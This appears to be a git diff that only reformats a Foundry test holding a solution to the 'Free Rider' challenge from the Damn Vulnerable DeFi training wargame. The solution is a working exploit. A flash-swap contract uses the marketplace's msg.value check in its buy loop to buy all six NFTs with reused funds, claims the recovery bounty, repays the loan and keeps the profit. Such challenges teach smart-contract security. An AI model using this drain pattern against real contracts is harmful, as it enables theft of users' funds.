@@ -125,7 +125,7 @@ contract FreeRiderChallenge is Test {
      */
     function test_freeRider() public checkSolvedByPlayer {
         // the original contract has vulnerability that the msg.sender send the money back to itself
-        // the money will send back to sender, so can use flashloan to do this 
+        // the money will send back to sender, so can use flashloan to do this
         // because the player has only 0.1 eth not enough for 90 eth's 0.3% fee
         // flashloan get 15 eth to buy one then continue buy the rest 5 nft with the marketplace eth
         // because the loop will not check the msg.value
@@ -135,9 +135,6 @@ contract FreeRiderChallenge is Test {
         // amount0Out is weth, to is the flasLoan contract
         bytes memory data = abi.encode("123");
         uniswapPair.swap(15 ether, 0, address(flashLoan), data);
-
-
-        
     }
 
     /**
@@ -161,71 +158,69 @@ contract FreeRiderChallenge is Test {
     }
 }
 
-
-
-
 // interface for flashLoan on Uniswap V2
 interface IUniswapV2Callee {
-    function uniswapV2Call(address sender, uint amount0, uint amount1, bytes calldata data) external;
+    function uniswapV2Call(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external;
 }
-
 
 contract MyFlashLoan is IUniswapV2Callee, IERC721Receiver {
     FreeRiderNFTMarketplace marketplace;
     DamnValuableNFT nft;
     FreeRiderRecoveryManager recoveryManager;
     WETH weth;
-    constructor(FreeRiderNFTMarketplace _marketplace, DamnValuableNFT _nft, FreeRiderRecoveryManager _recoveryManager, WETH _weth) {
+
+    constructor(
+        FreeRiderNFTMarketplace _marketplace,
+        DamnValuableNFT _nft,
+        FreeRiderRecoveryManager _recoveryManager,
+        WETH _weth
+    ) {
         marketplace = _marketplace;
         nft = _nft;
         recoveryManager = _recoveryManager;
         weth = _weth;
-
     }
 
-    function uniswapV2Call(address sender, uint amount0, uint amount1, bytes calldata data) external override {
+    function uniswapV2Call(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external override {
         // "flashloan received:", 90000000000000000000 [9e19], 0
-         console2.log("flashloan received:", amount0, amount1);
-         // change weth to eth
-         weth.withdraw(amount0);
-         // buy all 6 nft from marketplace
+        console2.log("flashloan received:", amount0, amount1);
+        // change weth to eth
+        weth.withdraw(amount0);
+        // buy all 6 nft from marketplace
         uint256[] memory ids = new uint256[](6);
         for (uint256 i = 0; i < 6; i++) {
-            ids[i] = i; 
+            ids[i] = i;
         }
         marketplace.buyMany{value: amount0}(ids);
         console2.log("ETH after buy nft:", address(this).balance);
-        console2.log("marktplace balance after sell all nft",address(marketplace).balance);
+        console2.log("marktplace balance after sell all nft", address(marketplace).balance);
         // transfer all nft to recoveryManager;
         // need use the safetransferfrom with decode data to trigger the onERC721Received from recoveryManager
         // need to decode the address(this) as recipient data to get paid
         bytes memory recipientDecodeData = abi.encode(address(this));
-       for (uint256 i = 0; i < 6; i++) {
-            nft.safeTransferFrom(address(this), address(recoveryManager), i,recipientDecodeData );
+        for (uint256 i = 0; i < 6; i++) {
+            nft.safeTransferFrom(address(this), address(recoveryManager), i, recipientDecodeData);
         }
         uint256 nftleft = nft.balanceOf(address(this));
         console2.log("eth balance:", address(this).balance);
-        
+
         // pay the flasLoan back
         uint256 fee = (amount0 * 3) / 997 + 1;
         uint256 amountToRepay = amount0 + fee;
         weth.deposit{value: amountToRepay}();
-        weth.transfer(msg.sender, amountToRepay);    
+        weth.transfer(msg.sender, amountToRepay);
         // send all left eth to tx.origin (player)
         payable(tx.origin).transfer(address(this).balance);
- 
     }
 
     // set the function to recive the NFT
-    function onERC721Received(   address operator,
-        address from,
-        uint256 tokenId,
-        bytes calldata data) external override returns (bytes4) {
-
+    function onERC721Received(address operator, address from, uint256 tokenId, bytes calldata data)
+        external
+        override
+        returns (bytes4)
+    {
         return IERC721Receiver.onERC721Received.selector;
     }
 
-    receive() external payable {
-        
-    }
+    receive() external payable {}
 }
